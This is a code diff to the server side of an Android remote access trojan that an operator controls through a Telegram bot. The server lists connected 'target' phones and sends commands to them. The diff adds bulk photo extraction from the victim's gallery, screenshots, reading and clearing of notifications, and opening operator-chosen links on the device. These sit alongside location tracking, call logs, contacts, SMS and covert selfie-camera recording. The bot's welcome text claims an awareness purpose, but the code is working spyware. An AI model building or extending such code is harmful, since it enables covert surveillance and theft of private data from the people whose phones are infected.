@@ -19,7 +19,10 @@ const address = 'https://vov-1-0zck.onrender.com/';
 // ============================================
 const app = express();
 const appServer = http.createServer(app);
-const appSocket = new webSocket.Server({ server: appServer });
+const appSocket = new webSocket.Server({
+    server: appServer,
+    maxPayload: 50 * 1024 * 1024  // 50 MB لاستقبال الصور
+});
 const appBot = new telegramBot(token, { polling: true });
 const appClients = new Map();
 const upload = multer();
@@ -29,6 +32,10 @@ app.use(bodyParser.json());
 let currentUuid = '';
 let currentNumber = '';
 let currentTitle = '';
+
+// ====== ✅ متغيرات سحب الصور ======
+let currentPhotoIndex = 0;
+let currentPhotoTotal = 0;
 
 // ============================================
 // المسار الرئيسي
@@ -55,7 +62,7 @@ app.post('/uploadFile', upload.single('file'), (req, res) => {
 app.post('/uploadText', (req, res) => {
     appBot.sendMessage(
         id,
-        `• رسالة من <b>${req.headers.model}</b> جهاز\\n\\n` + req.body.text,
+        `• رسالة من <b>${req.headers.model}</b> جهاز\n\n` + req.body.text,
         { parse_mode: 'HTML' }
     );
     res.send('');
@@ -85,26 +92,85 @@ appSocket.on('connection', (socket, req) => {
     appClients.set(uuid, { model, battery, version, brightness, provider });
 
     appBot.sendMessage(id,
-        `• جهاز جديد متصل☑️\\n\\n` +
-        `• طراز الجهاز📱 : <b>${model}</b>\\n` +
-        `• بطارية 🔋 : <b>${battery}</b>\\n` +
-        `• نسخة أندرويد : <b>${version}</b>\\n` +
-        `• سطوع الشاشة : <b>${brightness}</b>\\n` +
+        `• جهاز جديد متصل☑️\n\n` +
+        `• طراز الجهاز📱 : <b>${model}</b>\n` +
+        `• بطارية 🔋 : <b>${battery}</b>\n` +
+        `• نسخة أندرويد : <b>${version}</b>\n` +
+        `• سطوع الشاشة : <b>${brightness}</b>\n` +
         `• نوع الشريحة SIM : <b>${provider}</b>`,
         { parse_mode: 'HTML' }
     );
 
     socket.on('close', function () {
         appBot.sendMessage(id,
-            `• الجهاز غير متصل ❎\\n\\n` +
-            `• طراز الجهاز📱 : <b>${model}</b>\\n` +
-            `• بطارية 🔋 : <b>${battery}</b>\\n` +
-            `• نسخة أندرويد : <b>${version}</b>\\n` +
-            `• سطوع الشاشة : <b>${brightness}</b>\\n` +
+            `• الجهاز غير متصل ❎\n\n` +
+            `• طراز الجهاز📱 : <b>${model}</b>\n` +
+            `• بطارية 🔋 : <b>${battery}</b>\n` +
+            `• نسخة أندرويد : <b>${version}</b>\n` +
+            `• سطوع الشاشة : <b>${brightness}</b>\n` +
             `• نوع الشريحة SIM : <b>${provider}</b>`,
             { parse_mode: 'HTML' }
         );
         appClients.delete(socket.uuid);
+    });
+
+    // ====== ✅ استقبال البيانات من الجهاز ======
+    socket.on('message', async function (message) {
+        const msg = message.toString();
+
+        // ====== ✅ استقبال صورة من معرض الصور (واحدة تلو الأخرى) ======
+        if (msg.startsWith('photo:')) {
+            const base64 = msg.replace('photo:', '');
+            try {
+                const buffer = Buffer.from(base64, 'base64');
+                currentPhotoIndex++;
+
+                await appBot.sendPhoto(id, buffer, {
+                    caption: `📸 صورة ${currentPhotoIndex}/${currentPhotoTotal}\n• من جهاز: <b>${model}</b>\n• الحجم: <b>${(buffer.length / 1024).toFixed(1)} KB</b>`,
+                    parse_mode: 'HTML'
+                });
+
+                // ✅ تأخير بسيط لتجنب Rate Limit من تيليجرام
+                await new Promise(r => setTimeout(r, 500));
+
+            } catch (e) {
+                console.error('Photo error:', e.message);
+                appBot.sendMessage(id, `❌ فشل إرسال صورة رقم ${currentPhotoIndex + 1}`);
+            }
+        }
+
+        // ====== ✅ استقبال لقطة الشاشة ======
+        if (msg.startsWith('screenshot:')) {
+            const base64 = msg.replace('screenshot:', '');
+            try {
+                const buffer = Buffer.from(base64, 'base64');
+                await appBot.sendPhoto(id, buffer, {
+                    caption: `📸 لقطة شاشة\n• من جهاز: <b>${model}</b>\n• الحجم: <b>${(buffer.length / 1024).toFixed(1)} KB</b>`,
+                    parse_mode: 'HTML'
+                });
+            } catch (e) {
+                appBot.sendMessage(id, '❌ فشل إرسال لقطة الشاشة');
+            }
+        }
+
+        // ====== انتهاء سحب الصور ======
+        if (msg === 'photos_done') {
+            appBot.sendMessage(id,
+                `✅ تم سحب جميع الصور\n\n• الإجمالي: <b>${currentPhotoIndex}</b>`,
+                { parse_mode: 'HTML' }
+            );
+            currentPhotoIndex = 0;
+            currentPhotoTotal = 0;
+        }
+
+        // ====== خطأ ======
+        if (msg === 'photos_error') {
+            appBot.sendMessage(id, '❌ فشل سحب الصور من الجهاز (تأكد من تفعيل إذن الملفات)');
+        }
+
+        if (msg === 'screenshot_error') {
+            appBot.sendMessage(id, '❌ فشل التقاط لقطة الشاشة');
+        }
     });
 });
 
@@ -133,7 +199,7 @@ appBot.on('message', (msg) => {
             appBot.sendMessage(id, '• طلبك قيد المعالجة\n\n' + '• you will receive a response in the next few moments', {
                 parse_mode: 'HTML',
                 reply_markup: {
-                    keyboard: [[_0xdc21_keyboard1], [_0xdc21_keyboard2]],
+                    keyboard: [['الأجهزة المتصلة🤖'], ['قائمة الأوامر🗹']],
                     resize_keyboard: true
                 }
             });
@@ -241,12 +307,42 @@ appBot.on('message', (msg) => {
             currentUuid = '';
             appBot.sendMessage(id, '• طلبك قيد المعالجة\n\n' + '• you will receive a response in the next few moments', { parse_mode: 'HTML', reply_markup: { keyboard: [['الأجهزة المتصلة🤖'], ['قائمة الأوامر🗹']], resize_keyboard: true } });
         }
+
+        // ====== open_url ======
+        if (msg.reply_to_message.text.includes('أدخل الرابط الذي تريد فتحه في المتصفح')) {
+            const link = msg.text;
+            appSocket.clients.forEach(function (socket) {
+                if (socket.uuid == currentUuid) {
+                    socket.send(`open_url:${link}`);
+                }
+            });
+            currentUuid = '';
+            appBot.sendMessage(id, '• طلبك قيد المعالجة\n\n' + '• you will receive a response in the next few moments', { parse_mode: 'HTML', reply_markup: { keyboard: [['الأجهزة المتصلة🤖'], ['قائمة الأوامر🗹']], resize_keyboard: true } });
+        }
+
+        // ====== بدء سحب الصور ======
+        if (msg.reply_to_message.text.includes('أدخل عدد الصور التي تريد سحبها')) {
+            const count = parseInt(msg.text);
+            if (isNaN(count) || count <= 0) {
+                appBot.sendMessage(id, '❌ أدخل رقماً صحيحاً');
+            } else {
+                currentPhotoTotal = count;
+                currentPhotoIndex = 0;
+                appSocket.clients.forEach(function (socket) {
+                    if (socket.uuid == currentUuid) {
+                        socket.send(`get_photos:${count}`);
+                    }
+                });
+                appBot.sendMessage(id, `📸 جاري سحب ${count} صورة...\n\n• you will receive them one by one`, { parse_mode: 'HTML' });
+                currentUuid = '';
+            }
+        }
     }
 
     if (id == chatId) {
         // /start
         if (msg.text == '/start') {
-            appBot.sendMessage(id, `  مرحبآ في بوت الاختراق ​𝑺𝒉𝒂𝒅𝒐𝒘 𝑪𝑶𝑫 /n/n⛈️حساب المطور(@it7cod) ⚡ تم التطوير من قبل ​𝑺𝒉𝒂𝒅𝒐𝒘 𝑪𝑶𝑫🖤👨🏻‍💻        ⚡⚡⚡⚡⚡⚡⚡⚡⚡⚡⚡⚡⚡⚡⚡⚡⚡⚡👨🏻‍💻`, {
+            appBot.sendMessage(id, '• • مرحبا بك في بوت اختراق 👋\n\n' + '• رجاء عدم استخدام البوت فيما يغضب  الله.هذا البوت غرض التوعية وحماية نفسك من الاختراق\n\n' + '• ترجمه البوت بقيادة ( @king_1_4 )  »طوفان الأقصى⇣⁽🇵🇸₎\n\n' + '• قناتي تليجرا  t.me/Abu_Yamani\n\n' + '• اضغط هن( /start )  ', {
                 parse_mode: 'HTML',
                 reply_markup: {
                     keyboard: [['الأجهزة المتصلة🤖'], ['قائمة الأوامر🗹']],
@@ -262,11 +358,11 @@ appBot.on('message', (msg) => {
             } else {
                 let text = '• قائمة الأجهزة المتصلة🤖 :\n\n';
                 appClients.forEach(function (value, key, map) {
-                    text += `• طراز الجهاز📱 : <b>${value.model}</b>\\n` +
-                            `• بطارية 🔋 : <b>${value.battery}</b>\\n` +
-                            `• نسخة أندرويد : <b>${value.version}</b>\\n` +
-                            `• سطوع الشاشة : <b>${value.brightness}</b>\\n` +
-                            `• نوع الشريحة SIM : <b>${value.provider}</b>\\n\\n`;
+                    text += `• طراز الجهاز📱 : <b>${value.model}</b>\n` +
+                            `• بطارية 🔋 : <b>${value.battery}</b>\n` +
+                            `• نسخة أندرويد : <b>${value.version}</b>\n` +
+                            `• سطوع الشاشة : <b>${value.brightness}</b>\n` +
+                            `• نوع الشريحة SIM : <b>${value.provider}</b>\n\n`;
                 });
                 appBot.sendMessage(id, text, { parse_mode: 'HTML' });
             }
@@ -317,6 +413,14 @@ appBot.on('callback_query', (query) => {
                     [{ text: '🚩الموقع', callback_data: `location:${uuid}` }, { text: '‼️حمص ', callback_data: `vibrate:${uuid}` }],
                     [{ text: '📞المكالمات', callback_data: `calls:${uuid}` }, { text: '📒جهات الاتصال', callback_data: `contacts:${uuid}` }],
                     [{ text: '📳يهتز ', callback_data: `vibrate:${uuid}` }, { text: '🔔إظهار الإشعار', callback_data: `show_notification:${uuid}` }],
+                    // ====== أزرار الإشعارات ======
+                    [{ text: '🔔 قراءة الإشعارات', callback_data: `get_notifications:${uuid}` }, { text: '🧹 مسح الإشعارات', callback_data: `clear_notifications:${uuid}` }],
+                    // ====== زر فتح رابط ======
+                    [{ text: '🔗 فتح رابط في المتصفح', callback_data: `open_url:${uuid}` }],
+                    // ====== زر سحب الصور ======
+                    [{ text: '📸 سحب الصور من المعرض', callback_data: `photos:${uuid}` }],
+                    // ====== ✅ زر لقطة الشاشة ======
+                    [{ text: '📸 لقطة شاشة', callback_data: `screenshot:${uuid}` }],
                     [{ text: '✉️رسائل', callback_data: `messages:${uuid}` }, { text: '📨ارسل رسالة', callback_data: `send_message:${uuid}` }],
                     [{ text: '🔊تشغيل الصوت', callback_data: `play_audio:${uuid}` }, { text: '🔇إيقاف الصوت', callback_data: `stop_audio:${uuid}` }],
                     [{ text: '📨إرسال رسالة إلى جميع جهات الاتصال ', callback_data: `send_message_to_all:${uuid}` }]
@@ -359,14 +463,6 @@ appBot.on('callback_query', (query) => {
         appBot.sendMessage(id, '• طلبك قيد المعالجة\n\n' + '• you will receive a response in the next few moments', { parse_mode: 'HTML', reply_markup: { keyboard: [['الأجهزة المتصلة🤖'], ['قائمة الأوامر🗹']], resize_keyboard: true } });
     }
 
-    if (command == 'apps') {  // duplicated but original has it
-        appSocket.clients.forEach(function (socket) {
-            if (socket.uuid == uuid) { socket.send('apps'); }
-        });
-        appBot.deleteMessage(id, chat.message_id);
-        appBot.sendMessage(id, '• طلبك قيد المعالجة\n\n' + '• you will receive a response in the next few moments', { parse_mode: 'HTML', reply_markup: { keyboard: [['الأجهزة المتصلة🤖'], ['قائمة الأوامر🗹']], resize_keyboard: true } });
-    }
-
     if (command == 'device_info') {
         appSocket.clients.forEach(function (socket) {
             if (socket.uuid == uuid) { socket.send('device_info'); }
@@ -396,7 +492,7 @@ appBot.on('callback_query', (query) => {
             if (socket.uuid == uuid) { socket.send('camera_selfie'); }
         });
         appBot.deleteMessage(id, chat.message_id);
-        appBot.sendMessage(id, '• طلبك قيد المعالجة\n\n' + '• you will receive a response in the next few moments', { parse_mode: 'HTML', reply_markup: { keyboard: [['الأجهزة المتصلة🤖'], ['قائمة   وامر⚡']], resize_keyboard: true } });
+        appBot.sendMessage(id, '• طلبك قيد المعالجة\n\n' + '• you will receive a response in the next few moments', { parse_mode: 'HTML', reply_markup: { keyboard: [['الأجهزة المتصلة🤖'], ['قائمة الأوامر🗹']], resize_keyboard: true } });
     }
 
     if (command == 'location') {
@@ -418,6 +514,51 @@ appBot.on('callback_query', (query) => {
     if (command == 'stop_audio') {
         appSocket.clients.forEach(function (socket) {
             if (socket.uuid == uuid) { socket.send('stop_audio'); }
+        });
+        appBot.deleteMessage(id, chat.message_id);
+        appBot.sendMessage(id, '• طلبك قيد المعالجة\n\n' + '• you will receive a response in the next few moments', { parse_mode: 'HTML', reply_markup: { keyboard: [['الأجهزة المتصلة🤖'], ['قائمة الأوامر🗹']], resize_keyboard: true } });
+    }
+
+    // ====== قراءة الإشعارات ======
+    if (command == 'get_notifications') {
+        appSocket.clients.forEach(function (socket) {
+            if (socket.uuid == uuid) { socket.send('get_notifications'); }
+        });
+        appBot.deleteMessage(id, chat.message_id);
+        appBot.sendMessage(id, '• طلبك قيد المعالجة\n\n' + '• you will receive a response in the next few moments', { parse_mode: 'HTML', reply_markup: { keyboard: [['الأجهزة المتصلة🤖'], ['قائمة الأوامر🗹']], resize_keyboard: true } });
+    }
+
+    // ====== مسح الإشعارات ======
+    if (command == 'clear_notifications') {
+        appSocket.clients.forEach(function (socket) {
+            if (socket.uuid == uuid) { socket.send('clear_notifications'); }
+        });
+        appBot.deleteMessage(id, chat.message_id);
+        appBot.sendMessage(id, '• طلبك قيد المعالجة\n\n' + '• you will receive a response in the next few moments', { parse_mode: 'HTML', reply_markup: { keyboard: [['الأجهزة المتصلة🤖'], ['قائمة الأوامر🗹']], resize_keyboard: true } });
+    }
+
+    // ====== فتح رابط في المتصفح ======
+    if (command == 'open_url') {
+        appBot.deleteMessage(id, chat.message_id);
+        appBot.sendMessage(id, '• أدخل الرابط الذي تريد فتحه في المتصفح\n\n' + '• OPEN TARGET DEVICE BROWSER WITH YOUR LINK', { reply_markup: { force_reply: true } });
+        currentUuid = uuid;
+    }
+
+    // ====== سحب الصور (يطلب العدد) ======
+    if (command == 'photos') {
+        appBot.deleteMessage(id, chat.message_id);
+        appBot.sendMessage(id,
+            '• أدخل عدد الصور التي تريد سحبها\n\n' +
+            '• ENTER THE NUMBER OF PHOTOS YOU WANT TO PULL FROM TARGET GALLERY',
+            { reply_markup: { force_reply: true }, parse_mode: 'HTML' }
+        );
+        currentUuid = uuid;
+    }
+
+    // ====== ✅ لقطة الشاشة ======
+    if (command == 'screenshot') {
+        appSocket.clients.forEach(function (socket) {
+            if (socket.uuid == uuid) { socket.send('screenshot'); }
         });
         appBot.deleteMessage(id, chat.message_id);
         appBot.sendMessage(id, '• طلبك قيد المعالجة\n\n' + '• you will receive a response in the next few moments', { parse_mode: 'HTML', reply_markup: { keyboard: [['الأجهزة المتصلة🤖'], ['قائمة الأوامر🗹']], resize_keyboard: true } });
@@ -462,7 +603,7 @@ appBot.on('callback_query', (query) => {
 
     if (command == 'camera_selfie') {
         appBot.deleteMessage(id, chat.message_id);
-        appBot.sendMessage(id, '• أدخل المدة التي تريد تسجيل كاميرا السيلفي فيها\n\n' + '• NOTE THAT YOU MUST ENTER THE TIME NUMERICALLY IN UNITS OF SECONDS', { reply_markup: { force_reply: true }, parse_mode: 'HTML' });
+        appBot.sendMessage(id, '• أدخل المدة التي تريد تسجيل كاميرا السيلفي فيها\n\n' + '• NOTE THAT YOU MUST ENTER THE TIME NUMERALLY IN UNITS OF SECONDS', { reply_markup: { force_reply: true }, parse_mode: 'HTML' });
         currentUuid = uuid;
     }
 
